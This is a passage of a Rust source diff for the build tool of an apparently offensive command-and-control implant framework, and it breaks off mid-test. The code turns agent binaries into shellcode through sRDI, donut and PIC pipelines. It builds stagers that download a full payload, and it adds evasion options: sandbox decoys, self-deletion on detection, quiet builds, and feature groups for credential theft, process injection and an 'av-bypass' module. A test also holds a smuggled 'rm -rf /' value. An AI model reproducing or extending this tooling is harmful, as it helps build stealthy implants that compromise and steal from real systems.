     if cli.icon.is_some() || cli.icon_preset.is_some() || has_pe_info(&cli) {
-        match prepare_windows_resources(&cli, &project_root) {
-            Ok(v)   => icon_build = v,
-            Err(e)  => println!("[!] PE resource step failed: {:#} - continuing without icon/VERSIONINFO", e),
+        if cli.target.is_some() && target != "x86_64-pc-windows-gnu" {
+            // windres emits an x86_64 COFF object; linking it into another
+            // architecture's binary would corrupt the link step.
+            println!("[!] PE resources (icon/VERSIONINFO) are wired for x86_64-pc-windows-gnu only; skipping for {}", target);
+        } else {
+            match prepare_windows_resources(&cli, &project_root) {
+                Ok(v)   => icon_build = v,
+                Err(e)  => println!("[!] PE resource step failed: {:#} - continuing without icon/VERSIONINFO", e),
+            }
         }
     }
 
@@ -1370,7 +1920,16 @@ fn main() -> Result<()> {
     // of the ~82 field-name strings leak into the agent binary. The
     // --check-cfg registers the custom cfg so the unexpected_cfgs lint stays
     // quiet (mirrored in Cargo.toml [lints.rust] for plain `cargo check`).
-    let agent_cfg_flags = " --cfg agent_build --check-cfg=cfg(agent_build)";
+    // dep_mem_only is registered the same way; the cfg itself is only set
+    // for --deps mem-only builds. Agent-side enforcement lives in
+    // src/agent/deps.rs: under the cfg the DiskCache store is compiled out
+    // entirely and the store factory is forced to MemoryOnly, so the
+    // "memory-only" log line above describes a compile-time fact.
+    let mut agent_cfg_flags =
+        String::from(" --cfg agent_build --check-cfg=cfg(agent_build) --check-cfg=cfg(dep_mem_only)");
+    if dep_cfg.mem_only {
+        agent_cfg_flags.push_str(" --cfg dep_mem_only");
+    }
 
     // Preserve operator-provided RUSTFLAGS by appending, not overwriting.
     let rustflags = match std::env::var("RUSTFLAGS") {
@@ -1383,7 +1942,7 @@ fn main() -> Result<()> {
     let mut cmd = agent_compile_command(
         &cargo_bin, &project_root, target, &target_dir,
         &build_env_json, &rustflags, &z_args, bin_name, &cli,
-        is_nightly, &toolchain_channel,
+        &dep_cfg, is_nightly, &toolchain_channel,
     );
 
     println!("[*] cargo invocation: {:?} {:?}", cmd.get_program(), cmd.get_args());
@@ -1419,7 +1978,7 @@ fn main() -> Result<()> {
     // downstream path (copy / sRDI / donut / pipeline) consumes it:
     // reflective loaders reach DllMain via the PE entry point, rundll32
     // calls the DllMain export by name - both need a genuine DLL.
-    if bin_name == "client_dll" && target.contains("windows") {
+    if bin_name == "client_dll" && target.contains("windows") && target.contains("x86_64") {
         verify_client_dll(&src_path)?;
     }
 
@@ -1445,7 +2004,7 @@ fn main() -> Result<()> {
         })
         .unwrap_or_else(|| match cli.format {
             // Format-specific default artifact names (see docs/builder.md):
-            //   donut -> dist/donut_<id>.bin, bin -> dist/agent_pipeline_<id>.bin
+            // donut -> dist/donut_<id>.bin, bin -> dist/agent_pipeline_<id>.bin
             Format::Donut => format!("donut_{}", short_id),
             Format::Bin   => format!("agent_pipeline_{}", short_id),
             _ => format!("{}_{}_{}", format_name, platform_tag, short_id),
@@ -1488,6 +2047,7 @@ fn main() -> Result<()> {
         println!("[+] DLL:      {} bytes → shellcode: {} bytes", dll_bytes.len(), sc.len());
         println!("[i] Layout: 69-byte bootstrap + {}-byte RDI stub + DLL + user data", rcm::shellcode::RDI_STUB_LEN);
         println!("[i] Export hash: 0x{:08X} (0x10 = DllMain only), flags: {}", opts.function_hash, opts.flags);
+        record_build_registry(&cli, &project_root, &build_id, &final_profile.name, Some(&dest_path));
         return Ok(());
     }
 
@@ -1519,6 +2079,7 @@ fn main() -> Result<()> {
         println!("[+] Format:   {} ({:?} encoding)", format_name, cli.sc_output);
         println!("[+] Profile:  {}", final_profile.name);
         println!("[+] donut:    {} -> {} bytes of shellcode", src_path.display(), raw.len());
+        record_build_registry(&cli, &project_root, &build_id, &final_profile.name, Some(&dest_path));
         return Ok(());
     }
 
@@ -1552,6 +2113,7 @@ fn main() -> Result<()> {
         println!("[+] PE:       {} bytes -> shellcode: {} bytes", pe_bytes.len(), sc.len());
         println!("[i] Layout: 69-byte bootstrap + {}-byte OEP stub + PE + user data", rcm::shellcode::EXE_STUB_LEN);
         println!("[i] Entry: original entry point called as entry(rcx=image base, rdx=1, r8=NULL)");
+        record_build_registry(&cli, &project_root, &build_id, &final_profile.name, Some(&dest_path));
         return Ok(());
     }
 
@@ -1580,6 +2142,7 @@ fn main() -> Result<()> {
         println!("[+] Format:   {} (pipeline: {})", format_name, stages.join(","));
         println!("[+] Profile:  {}", final_profile.name);
         println!("[+] Output:   {} bytes", out.len());
+        record_build_registry(&cli, &project_root, &build_id, &final_profile.name, Some(&dest_path));
         return Ok(());
     }
 
@@ -1608,6 +2171,11 @@ fn main() -> Result<()> {
         );
     }
 
+    // Persist the completed record (artifact path/size/sha256) to the
+    // build registry - replaces the exe-less line written by
+    // try_update_local_db for this build_id.
+    record_build_registry(&cli, &project_root, &build_id, &final_profile.name, Some(&dest_path));
+
     // Stager builds also produce the full-agent payload the stager
     // downloads at runtime: GET /stage/<build_id> on the server serves
     // dist/staged_<build_id>.payload. Built with the SAME config blob and
@@ -1617,7 +2185,7 @@ fn main() -> Result<()> {
         build_staged_agent(
             &cli, &project_root, &cargo_bin, target, &target_dir,
             &build_env_json, &rustflags, &z_args, &dist_dir, &build_id,
-            is_nightly, &toolchain_channel,
+            &dep_cfg, is_nightly, &toolchain_channel,
         )?;
     }
 
@@ -1631,11 +2199,30 @@ fn main() -> Result<()> {
     Ok(())
 }
 
+/// A6: validate a --target cross-compilation triple before it reaches a
+/// cargo invocation: must look like a real LLVM target triple (>= 3
+/// hyphen-separated components, ASCII alnum/-/_, bounded length). This is
+/// a shape check, not an allowlist - any rustup-installable target is
+/// legitimate.
+fn validate_cross_target(t: &str) -> Result<(), String> {
+    if t.is_empty() || t.len() > 128 {
+        return Err("target triple is empty or implausibly long".to_string());
+    }
+    if !t.chars().all(|c| c.is_ascii_alphanumeric() || c == '-' || c == '_') {
+        return Err("target triple contains characters outside [A-Za-z0-9-_]".to_string());
+    }
+    if t.split('-').count() < 3 {
+        return Err("not a target triple (expected <arch>-<vendor>-<sys>[-<abi>])".to_string());
+    }
+    Ok(())
+}
+
 /// Assemble the cargo Command for an AGENT compile. The primary agent
 /// compile and the stager's staged-payload compile both go through this so
 /// the invocation can never diverge: same cargo -Z flags (trim-paths,
 /// build-std), same RUSTFLAGS (incl. -Cpanic=immediate-abort), same config
-/// blob, quiet feature, VM opt-out, toolchain pin and home propagation.
+/// blob, quiet feature, dep feature/ABI/preload stamp, VM opt-out,
+/// toolchain pin and home propagation.
 #[allow(clippy::too_many_arguments)]
 fn agent_compile_command(
     cargo_bin: &Path,
@@ -1647,6 +2234,7 @@ fn agent_compile_command(
     z_args: &[String],
     bin_name: &str,
     cli: &Cli,
+    dep: &DepBuildConfig,
     is_nightly: bool,
     toolchain_channel: &str,
 ) -> Command {
@@ -1667,20 +2255,72 @@ fn agent_compile_command(
     for z in z_args {
         cmd.arg(z);
     }
+    // CI compile profile (--ci-profile): override ONLY the [profile.release]
+    // LTO knobs for this agent compile - lto=true -> "thin" and
+    // codegen-units=1 -> 16 (cargo then passes -C lto=thin and
+    // -C codegen-units=16 to rustc instead of -C lto and
+    // -C codegen-units=1). This MUST go through cargo --config, not
+    // RUSTFLAGS: cargo still forwards the manifest profile values as rustc
+    // flags, and rustc hard-errors on a singleton -C option given twice
+    // ("Option `lto` given more than once"). --config overrides the
+    // manifest value itself, so each flag is emitted exactly once.
+    // opt-level "z", panic "abort", strip, the -Z flags (trim-paths,
+    // build-std) and every RUSTFLAGS remap/allow flag are untouched, so the
+    // resulting binary keeps the identical opsec string surface.
+    if cli.ci_profile {
+        cmd.arg("--config").arg(r#"profile.release.lto="thin""#);
+        cmd.arg("--config").arg("profile.release.codegen-units=16");
+    }
     // Bake the --allow-vm opt-out into the agent: detection.rs reads
     // RCM_AGENT_ALLOW_VM via option_env! at agent compile time and skips
     // the VM/sandbox check when it is set.
     if cli.allow_vm {
         cmd.env("RCM_AGENT_ALLOW_VM", "1");
     }
-    // agent-quiet is an rcm feature: namespaced as rcm/agent-quiet when the
-    // client_dll member crate is the build target.
-    if !cli.debug {
-        if bin_name == "client_dll" {
-            cmd.args(["--features", "rcm/agent-quiet"]);
-        } else {
-            cmd.args(["--features", "agent-quiet"]);
+    // Bake the --self-delete-on-detection opt-in the same way:
+    // selfdefense.rs reads RCM_SELF_DELETE_ON_DETECTION via option_env! at
+    // agent compile time; the runtime env var of the same name overrides.
+    if cli.self_delete_on_detection {
+        cmd.env("RCM_SELF_DELETE_ON_DETECTION", "1");
+    }
+    // Feature selection: the skeleton (default) strips the dep capability
+    // groups (dep-cred-native/dep-injection/dep-media/dep-ps), --deps
+    // extras are appended, and non-debug builds keep agent-quiet. Features
+    // are rcm features: namespaced as rcm/<feature> when the client_dll
+    // member crate is the build target.
+    let features = assemble_feature_list(cli.full, cli.debug, cli.console, &dep.features);
+    if bin_name == "client_dll" {
+        // cargo's --no-default-features applies to the SELECTED package
+        // (client_dll, which defines no features) - rcm's default features
+        // stay on for cdylib member builds. The selection still forwards.
+        if !cli.full {
+            println!("[!] skeleton with dll-based formats: rcm default features stay ON \
+                      (cargo limitation for -p client_dll); forwarding rcm/<feature> selection.");
         }
+        if !features.is_empty() {
+            let ns: Vec<String> = features.iter().map(|f| format!("rcm/{}", f)).collect();
+            cmd.args(["--features", &ns.join(",")]);
+        }
+    } else {
+        if !cli.full {
+            cmd.arg("--no-default-features");
+        }
+        if !features.is_empty() {
+            cmd.args(["--features", &features.join(",")]);
+        }
+    }
+    // Dep system stamp: build.rs reads these env vars and generates
+    // $OUT_DIR/dep_stamp.rs (DEP_ABI / DEP_MODE_DEFAULT / DEP_MEM_ONLY)
+    // and $OUT_DIR/embedded_deps.rs (the preload store). The agent-side
+    // module (src/agent/deps.rs, F1) includes them and reports DEP_ABI in
+    // its check-in.
+    cmd.env("RCM_DEP_ABI", &dep.abi);
+    cmd.env("RCM_DEP_MODE", dep.mode);
+    if dep.mem_only {
+        cmd.env("RCM_DEP_MEM_ONLY", "1");
+    }
+    if let Some(preload) = &dep.preload_json {
+        cmd.env("RCM_DEP_PRELOAD", preload);
     }
     // Propagate CARGO_HOME / RUSTUP_HOME (defaults match the Docker image).
     match std::env::var("CARGO_HOME") {
@@ -1720,13 +2360,14 @@ fn build_staged_agent(
     z_args: &[String],
     dist_dir: &Path,
     build_id: &str,
+    dep: &DepBuildConfig,
     is_nightly: bool,
     toolchain_channel: &str,
 ) -> Result<()> {
     println!("[*] Stager: building the full-agent payload to stage (client bin)...");
     let mut cmd = agent_compile_command(
         cargo_bin, project_root, target, target_dir,
-        build_env_json, rustflags, z_args, "client", cli,
+        build_env_json, rustflags, z_args, "client", cli, dep,
         is_nightly, toolchain_channel,
     );
     let status = cmd.status()
@@ -1970,10 +2611,15 @@ fn save_server_artifacts(project_root: &Path, build_id: &str, key: &SigningKey, 
     Ok(())
 }
 
-fn try_update_local_db(project_root: &Path, build_id: &str, key: &SigningKey, profile: &MalleableProfile, challenge_key: &[u8; 32]) -> Result<()> {
+fn try_update_local_db(project_root: &Path, build_id: &str, key: &SigningKey, profile: &MalleableProfile, challenge_key: &[u8; 32], cli: &Cli) -> Result<()> {
     // Anchor the DB to the project root: opened CWD-relative, a builder run
     // from another directory would register keys into a stray c2_audit.db.
-    let db_path = project_root.join("c2_audit.db");
+    // RCM_DB_PATH (docker-compose) must match the server's database::init
+    // so build_keys land in the same file the server authenticates against.
+    let db_path = match std::env::var("RCM_DB_PATH") {
+        Ok(p) if !p.is_empty() => PathBuf::from(p),
+        _ => project_root.join("c2_audit.db"),
+    };
     let conn = Connection::open(&db_path)?;
 
     conn.execute(
@@ -2007,7 +2653,53 @@ fn try_update_local_db(project_root: &Path, build_id: &str, key: &SigningKey, pr
     )?;
 
     println!("[+] Automatically registered Build ID '{}' (Profile: {}) in local database.", build_id, profile.name);
+
+    // Also log the build to the persistent JSONL registry (data/builds/
+    // builds.jsonl). The artifact does not exist yet at this point in
+    // main(), so exe fields stay empty; each success epilogue below
+    // appends the completed record for the same build_id and the registry
+    // reader keeps the latest line per id.
+    record_build_registry(cli, project_root, build_id, &profile.name, None);
     Ok(())
+}
+
+/// Append one record to the persistent build registry (data/builds/
+/// builds.jsonl) so the panel's Builds page lists the build with a working
+/// download URL across server restarts. `exe_path` is None when called
+/// before the artifact exists (from try_update_local_db) and Some from the
+/// success epilogues; the registry reader collapses each build_id to its
+/// latest record. Never fatal: a registry hiccup must not fail an
+/// otherwise-good build.
+fn record_build_registry(cli: &Cli, project_root: &Path, build_id: &str, profile_name: &str, exe_path: Option<&Path>) {
+    // Bind PossibleValues first: get_name() borrows from them.
+    let platform_pv  = cli.platform.to_possible_value();
+    let transport_pv = cli.transport.to_possible_value();
+    let mut rec = rcm::builds_registry::BuildRecord::new(build_id, build_originator());
+    rec.platform  = platform_pv.map(|p| p.get_name().to_string()).unwrap_or_default();
+    rec.transport = transport_pv.map(|t| t.get_name().to_string()).unwrap_or_default();
+    rec.host      = cli.host.clone();
+    rec.port      = cli.port.clone();
+    rec.profile   = profile_name.to_string();
+    rec.skeleton  = cli.skeleton;
+    rec.full      = cli.full;
+    rec.deps      = cli.deps.as_deref().map(|d| {
+        d.split(',').map(|s| s.trim().to_string())
+            .filter(|s| !s.is_empty()).collect()
+    }).unwrap_or_default();
+    let rec = match exe_path {
+        Some(p) => rcm::builds_registry::with_artifact(rec, p),
+        None    => rec,
+    };
+    if let Err(e) = rcm::builds_registry::append_record(project_root, &rec) {
+        println!("[!] Could not append build registry record: {}", e);
+    }
+}
+
+/// Registry "built_by" for CLI builds: the OS user when resolvable.
+fn build_originator() -> String {
+    std::env::var("USER")
+        .or_else(|_| std::env::var("USERNAME"))
+        .unwrap_or_else(|_| "builder-cli".into())
 }
 
 fn construct_builtin_profile(arg: &ProfileArg) -> MalleableProfile {
@@ -2074,10 +2766,10 @@ fn sc_encoding(cli: &Cli) -> (rcm::shellcode::ShellcodeEncoding, &'static str) {
 }
 
 /// Locate the donut generator binary. Checks (in order):
-///   1. $DONUT_PATH
-///   2. /opt/rcm/donut - baked into the rcm-server Docker image
-///   3. <project_root>/tools/donut/donut - vendored build
-///   4. `donut` in $PATH
+/// 1. $DONUT_PATH
+/// 2. /opt/rcm/donut - baked into the rcm-server Docker image
+/// 3. <project_root>/tools/donut/donut - vendored build
+/// 4. `donut` in $PATH
 fn find_donut(project_root: &Path) -> Option<PathBuf> {
     if let Ok(p) = std::env::var("DONUT_PATH") {
         let pb = PathBuf::from(&p);
@@ -2136,10 +2828,10 @@ fn run_donut(donut: &Path, input: &Path) -> Result<Vec<u8>> {
 /// Compile a C source file to position-independent x86_64 shellcode.
 ///
 /// Recipe (proven against templates/pic_template.c and tools/pe_stub.c):
-///   mingw-gcc -Os -fno-builtin -fno-ident -fno-asynchronous-unwind-tables
-///             -fno-stack-protector -fomit-frame-pointer -nostdlib
-///             -Wl,-e,go -Wl,--build-id=none <src> -o pic.exe
-///   objcopy -O binary --only-section=.text pic.exe pic.bin
+/// mingw-gcc -Os -fno-builtin -fno-ident -fno-asynchronous-unwind-tables
+/// -fno-stack-protector -fomit-frame-pointer -nostdlib
+/// -Wl,-e,go -Wl,--build-id=none <src> -o pic.exe
+/// objcopy -O binary --only-section=.text pic.exe pic.bin
 ///
 /// ENTRY CONVENTION: the entry symbol is `go` (no CRT, no args, returns via
 /// `ret`). It must be the only out-of-line function so it lands at offset 0
@@ -2303,6 +2995,7 @@ fn build_pic_c(cli: &Cli, project_root: &Path) -> Result<()> {
     println!("[+] Binary: {}", dest_path.display());
     println!("[+] Format:   pic_c ({:?} encoding)", cli.sc_output);
     println!("[+] PIC:      {} bytes (entry: `go` at offset 0 of .text)", bytes.len());
+    record_build_registry(&cli, project_root, &id, "pic_c", Some(&dest_path));
     Ok(())
 }
 
@@ -2410,12 +3103,35 @@ fn run_pic_pipeline(
     println!("[+] Binary: {}", dest_path.display());
     println!("[+] Format:   bin (pipeline: {})", stages.join(","));
     println!("[+] Output:   {} bytes", out.len());
+    record_build_registry(cli, project_root, short_id, "pic-pipeline", Some(&dest_path));
     Ok(())
 }
 
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    // ── A6: --target cross-target validation ────────────────────────────
+
+    #[test]
+    fn cross_target_accepts_real_triples() {
+        for t in [
+            "armv7-unknown-linux-musleabihf",
+            "aarch64-unknown-linux-musl",
+            "armv7-unknown-linux-gnueabihf",
+            "aarch64-pc-windows-msvc",
+            "x86_64-pc-windows-gnu",
+        ] {
+            assert!(validate_cross_target(t).is_ok(), "rejected: {t}");
+        }
+    }
+
+    #[test]
+    fn cross_target_rejects_garbage() {
+        for bad in ["", "x86_64", "armv7; rm -rf /", "a b c", "../etc", "x".repeat(300).as_str()] {
+            assert!(validate_cross_target(bad).is_err(), "accepted: {bad}");
+        }
+    }
 
     #[test]
     fn parse_channel_dated_nightly() {
@@ -2540,6 +3256,60 @@ mod tests {
     }
 
     #[test]
+    fn self_delete_flag_parses_and_defaults_off() {
+        // Default off, mirroring --allow-vm.
+        let cli = cli_with(&["builder"]);
+        assert!(!cli.self_delete_on_detection);
+        assert!(!cli.allow_vm);
+        let cli = cli_with(&["builder", "--self-delete-on-detection"]);
+        assert!(cli.self_delete_on_detection);
+    }
+
+    // ── sandbox decoy flags ───────────────────────────────────────────
+
+    #[test]
+    fn sandbox_policy_flag_parses_and_validates() {
+        // Default: no builder override (runtime layers decide).
+        let cli = cli_with(&["builder"]);
+        assert!(cli.sandbox_policy.is_none());
+        assert!(cli.decoy_message.is_none());
+        // Every supported policy parses.
+        for p in ["decoy", "quiet-exit", "self-remove", "ignore"] {
+            let cli = cli_with(&["builder", "--sandbox-policy", p]);
+            assert_eq!(cli.sandbox_policy.as_deref(), Some(p));
+        }
+        // Unknown policies are rejected by clap.
+        assert!(Cli::try_parse_from(["builder", "--sandbox-policy", "decoys"]).is_err());
+        assert!(Cli::try_parse_from(["builder", "--sandbox-policy", "self_remove"]).is_err());
+    }
+
+    #[test]
+    fn decoy_message_flag_parses_any_string() {
+        let cli = cli_with(&["builder", "--decoy-message", "error: loader blew up"]);
+        assert_eq!(cli.decoy_message.as_deref(), Some("error: loader blew up"));
+        // Empty string is legal (silent decoy).
+        let cli = cli_with(&["builder", "--decoy-message", ""]);
+        assert_eq!(cli.decoy_message.as_deref(), Some(""));
+    }
+
+    #[test]
+    fn allow_vm_drops_baked_decoy_overrides() {
+        // No conflict: values pass through unchanged.
+        let (p, m, conflict) = compose_sandbox_policy(false, Some("decoy".into()), Some("m".into()));
+        assert_eq!((p.as_deref(), m.as_deref(), conflict), (Some("decoy"), Some("m"), false));
+        let (p, m, conflict) = compose_sandbox_policy(false, None, None);
+        assert_eq!((p, m, conflict), (None, None, false));
+        // --allow-vm wins: overrides dropped, conflict reported.
+        let (p, m, conflict) = compose_sandbox_policy(true, Some("ignore".into()), None);
+        assert_eq!((p, m, conflict), (None, None, true));
+        let (p, m, conflict) = compose_sandbox_policy(true, None, Some("m".into()));
+        assert_eq!((p, m, conflict), (None, None, true));
+        // --allow-vm alone is not a conflict.
+        let (p, m, conflict) = compose_sandbox_policy(true, None, None);
+        assert_eq!((p, m, conflict), (None, None, false));
+    }
+
+    #[test]
     fn signing_default_on_when_cert_available() {
         // Explicit --sign-cert.
         let dir = root_with_default_cert(false, "on-flag");
@@ -2568,5 +3338,436 @@ mod tests {
         let cli = cli_with(&["builder", "--sign"]);
         assert!(signing_enabled(&cli, &dir));
         let _ = fs::remove_dir_all(&dir);
+    }
+
+    // ── dep packaging: --deps CSV / feature map ───────────────────────
+
+    #[test]
+    fn deps_csv_empty_and_plain_features() {
+        // No mem-only token: features pass through, deduplicated, trimmed.
+        let (f, m) = parse_deps_csv("dep-media").unwrap();
+        assert_eq!(f, vec!["dep-media".to_string()]);
+        assert!(!m);
+        let (f, m) = parse_deps_csv(" dep-media , dep-cred-native ,dep-media ").unwrap();
+        assert_eq!(f, vec!["dep-media".to_string(), "dep-cred-native".to_string()]);
+        assert!(!m);
+    }
+
+    #[test]
+    fn deps_csv_mem_only_is_not_a_feature() {
+        let (f, m) = parse_deps_csv("mem-only").unwrap();
+        assert!(f.is_empty());
+        assert!(m);
+        // Mixed with real features, order kept, token removed.
+        let (f, m) = parse_deps_csv("dep-injection,mem-only,dep-media").unwrap();
+        assert_eq!(f, vec!["dep-injection".to_string(), "dep-media".to_string()]);
+        assert!(m);
+    }
+
+    #[test]
+    fn deps_csv_rejects_bad_tokens() {
+        assert!(parse_deps_csv("dep-media,,dep-cred-native").is_err());
+        assert!(parse_deps_csv("dep media").is_err());
+        assert!(parse_deps_csv("../evil").is_err());
+        assert!(parse_deps_csv(&"a".repeat(65)).is_err());
+    }
+
+    // ── dep packaging: feature list assembly ──────────────────────────
+
+    #[test]
+    fn feature_list_full_build_is_full_plus_agent_quiet() {
+        // --full: the complete meta-feature (the pre-skeleton default).
+        assert_eq!(
+            assemble_feature_list(true, false, false, &[]),
+            vec!["full".to_string(), "agent-quiet".to_string()]
+        );
+        assert_eq!(assemble_feature_list(true, true, false, &[]), vec!["full".to_string()]);
+    }
+
+    #[test]
+    fn feature_list_skeleton_is_default_and_extras() {
+        // Skeleton is the DEFAULT profile: no flags -> core only.
+        assert_eq!(
+            assemble_feature_list(false, false, false, &[]),
+            vec!["core".to_string(), "agent-quiet".to_string()]
+        );
+        assert_eq!(
+            assemble_feature_list(false, true, false, &["dep-media".to_string()]),
+            vec!["core".to_string(), "dep-media".to_string()]
+        );
+        // Explicit agent-quiet via --deps is not duplicated.
+        assert_eq!(
+            assemble_feature_list(true, false, false, &["agent-quiet".to_string()]),
+            vec!["full".to_string(), "agent-quiet".to_string()]
+        );
+    }
+
+    #[test]
+    fn feature_list_console_flag_adds_console_subsystem() {
+        // --console on the default skeleton: core + console-subsystem.
+        assert_eq!(
+            assemble_feature_list(false, false, true, &[]),
+            vec!["core".to_string(), "console-subsystem".to_string(), "agent-quiet".to_string()]
+        );
+        // --console with --full: the meta-feature stays first.
+        assert_eq!(
+            assemble_feature_list(true, false, true, &[]),
+            vec!["full".to_string(), "console-subsystem".to_string(), "agent-quiet".to_string()]
+        );
+        // Debug build: agent-quiet is omitted, console-subsystem stays.
+        assert_eq!(
+            assemble_feature_list(false, true, true, &[]),
+            vec!["core".to_string(), "console-subsystem".to_string()]
+        );
+        // An explicit console-subsystem in --deps is not duplicated.
+        assert_eq!(
+            assemble_feature_list(false, false, true, &["console-subsystem".to_string()]),
+            vec!["core".to_string(), "console-subsystem".to_string(), "agent-quiet".to_string()]
+        );
+    }
+
+    #[test]
+    fn cli_console_flag_parses() {
+        assert!(cli_with(&["builder", "--console"]).console);
+        assert!(!cli_with(&["builder"]).console);
+    }
+
+    #[test]
+    fn deps_csv_shorthands_map_to_dep_features() {
+        // The DEP_MISSING stub hint "--deps ps" must work verbatim.
+        assert_eq!(
+            parse_deps_csv("ps").unwrap().0,
+            vec!["dep-ps".to_string()]
+        );
+        assert_eq!(
+            parse_deps_csv("media,cred-native,injection").unwrap().0,
+            vec!["dep-media".to_string(), "dep-cred-native".to_string(), "dep-injection".to_string()]
+        );
+        // Long forms pass through unchanged; duplicates collapse.
+        assert_eq!(
+            parse_deps_csv("dep-media,media").unwrap().0,
+            vec!["dep-media".to_string()]
+        );
+    }
+
+    // ── dep packaging: preload spec parsing ───────────────────────────
+
+    #[test]
+    fn preload_spec_ok() {
+        let v = parse_preload_spec("av-bypass@1.0.0, runner@2.3.1 ").unwrap();
+        assert_eq!(v, vec![
+            ("av-bypass".to_string(), "1.0.0".to_string()),
+            ("runner".to_string(), "2.3.1".to_string()),
+        ]);
+    }
+
+    #[test]
+    fn preload_spec_rejects_bad_input() {
+        assert!(parse_preload_spec("no-version").is_err());
+        assert!(parse_preload_spec("id@").is_err());
+        assert!(parse_preload_spec("@1.0.0").is_err());
+        assert!(parse_preload_spec("a@1.0.0,,b@2.0.0").is_err());
+        assert!(parse_preload_spec("../escape@1.0.0").is_err());
+        assert!(parse_preload_spec("id@1.0.0/../../x").is_err());
+        assert!(parse_preload_spec("id@1.0.0,id@2.0.0").is_err()); // duplicate id
+        assert!(parse_preload_spec("id@1.0.0@extra").is_err());
+    }
+
+    // ── dep packaging: ABI stamping ───────────────────────────────────
+
+    #[test]
+    fn dep_abi_accepts_triplet() {
+        assert!(validate_dep_abi(DEFAULT_DEP_ABI).is_ok());
+        assert!(validate_dep_abi("0.0.0").is_ok());
+        assert!(validate_dep_abi("12.345.6").is_ok());
+    }
+
+    #[test]
+    fn dep_abi_rejects_non_triplet() {
+        assert!(validate_dep_abi("").is_err());
+        assert!(validate_dep_abi("1.0").is_err());
+        assert!(validate_dep_abi("1.0.0.0").is_err());
+        assert!(validate_dep_abi("1.0.x").is_err());
+        assert!(validate_dep_abi("v1.0.0").is_err());
+        assert!(validate_dep_abi("1..0").is_err());
+    }
+
+    // ── dep packaging: preload descriptor from a temp depot ───────────
+
+    /// Plant a depot entry: <id>-<version>.dep + .manifest.json (flat depot).
+    fn depot_with_entry(tag: &str, id: &str, ver: &str, manifest: &serde_json::Value) -> PathBuf {
+        let dir = std::env::temp_dir()
+            .join(format!("rcm-depot-test-{}-{}", tag, std::process::id()));
+        let _ = fs::remove_dir_all(&dir);
+        fs::create_dir_all(&dir).unwrap();
+        fs::write(dir.join(format!("{}-{}.dep", id, ver)), b"RCMDEP01-ciphertext").unwrap();
+        fs::write(
+            dir.join(format!("{}-{}.manifest.json", id, ver)),
+            serde_json::to_string(manifest).unwrap(),
+        ).unwrap();
+        dir
+    }
+
+    fn good_manifest(id: &str, ver: &str) -> serde_json::Value {
+        json!({
+            "id": id,
+            "version": ver,
+            "sha256": "a".repeat(64),
+            "size": 42,
+            "platforms": ["linux", "windows"],
+            "min_agent_abi": "1.0.0",
+            "min_server": "0.1.0",
+            "capabilities": ["exec"],
+            "kind": "rhai",
+            "signature": "c".repeat(128)
+        })
+    }
+
+    #[test]
+    fn preload_descriptor_happy_path() {
+        let dir = depot_with_entry("ok", "av-bypass", "1.0.0", &good_manifest("av-bypass", "1.0.0"));
+        let json = build_preload_json(&dir, &[("av-bypass".into(), "1.0.0".into())]).unwrap();
+        let entries: serde_json::Value = serde_json::from_str(&json).unwrap();
+        let arr = entries.as_array().unwrap();
+        assert_eq!(arr.len(), 1);
+        // Manifest rides along verbatim; blob path is absolute and exists.
+        assert_eq!(arr[0]["manifest"]["id"], "av-bypass");
+        assert_eq!(arr[0]["manifest"]["kind"], "rhai");
+        let blob = arr[0]["blob_path"].as_str().unwrap();
+        assert!(Path::new(blob).is_absolute());
+        assert!(Path::new(blob).is_file());
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn preload_descriptor_missing_blob_fails() {
+        let dir = std::env::temp_dir()
+            .join(format!("rcm-depot-test-noblob-{}", std::process::id()));
+        let _ = fs::remove_dir_all(&dir);
+        fs::create_dir_all(&dir).unwrap();
+        assert!(build_preload_json(&dir, &[("ghost".into(), "1.0.0".into())]).is_err());
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn preload_descriptor_rejects_manifest_mismatches() {
+        // Manifest id/version must match the requested spec.
+        let dir = depot_with_entry("mismatch", "av-bypass", "1.0.0", &good_manifest("other", "1.0.0"));
+        assert!(build_preload_json(&dir, &[("av-bypass".into(), "1.0.0".into())]).is_err());
+        let _ = fs::remove_dir_all(&dir);
+
+        // Unknown kind.
+        let mut m = good_manifest("k", "1.0.0");
+        m["kind"] = json!("powershell");
+        let dir = depot_with_entry("kind", "k", "1.0.0", &m);
+        assert!(build_preload_json(&dir, &[("k".into(), "1.0.0".into())]).is_err());
+        let _ = fs::remove_dir_all(&dir);
+
+        // Missing required field.
+        let mut m = good_manifest("f", "1.0.0");
+        m.as_object_mut().unwrap().remove("sha256");
+        let dir = depot_with_entry("field", "f", "1.0.0", &m);
+        assert!(build_preload_json(&dir, &[("f".into(), "1.0.0".into())]).is_err());
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn manifest_validation_type_checks() {
+        let file = Path::new("test.manifest.json");
+        // Bad sha256.
+        let mut m = good_manifest("x", "1.0.0");
+        m["sha256"] = json!("not-hex");
+        assert!(validate_dep_manifest(&m, "x", "1.0.0", file).is_err());
+        // platforms must be an array.
+        let mut m = good_manifest("x", "1.0.0");
+        m["platforms"] = json!("linux");
+        assert!(validate_dep_manifest(&m, "x", "1.0.0", file).is_err());
+        // size must be an unsigned integer.
+        let mut m = good_manifest("x", "1.0.0");
+        m["size"] = json!("42");
+        assert!(validate_dep_manifest(&m, "x", "1.0.0", file).is_err());
+        // Every dep kind from the contract is accepted.
+        for kind in DEP_KINDS {
+            let mut m = good_manifest("x", "1.0.0");
+            m["kind"] = json!(kind);
+            assert!(validate_dep_manifest(&m, "x", "1.0.0", file).is_ok());
+        }
+    }
+
+    // ── dep packaging: full CLI wiring ────────────────────────────────
+
+    #[test]
+    fn dep_config_defaults_match_contract() {
+        let cli = cli_with(&["builder"]);
+        let cfg = build_dep_config(&cli).unwrap();
+        assert_eq!(cfg.abi, "1.0.0");
+        assert_eq!(cfg.mode, "disk");
+        assert!(!cfg.mem_only);
+        assert!(cfg.features.is_empty());
+        assert!(cfg.preload_json.is_none());
+    }
+
+    #[test]
+    fn dep_config_mem_only_and_abi_override() {
+        let cli = cli_with(&["builder", "--deps", "mem-only", "--dep-abi", "2.1.0"]);
+        let cfg = build_dep_config(&cli).unwrap();
+        assert_eq!(cfg.abi, "2.1.0");
+        assert_eq!(cfg.mode, "memory");
+        assert!(cfg.mem_only);
+        assert!(cfg.features.is_empty());
+    }
+
+    #[test]
+    fn dep_config_preload_needs_depot_dir() {
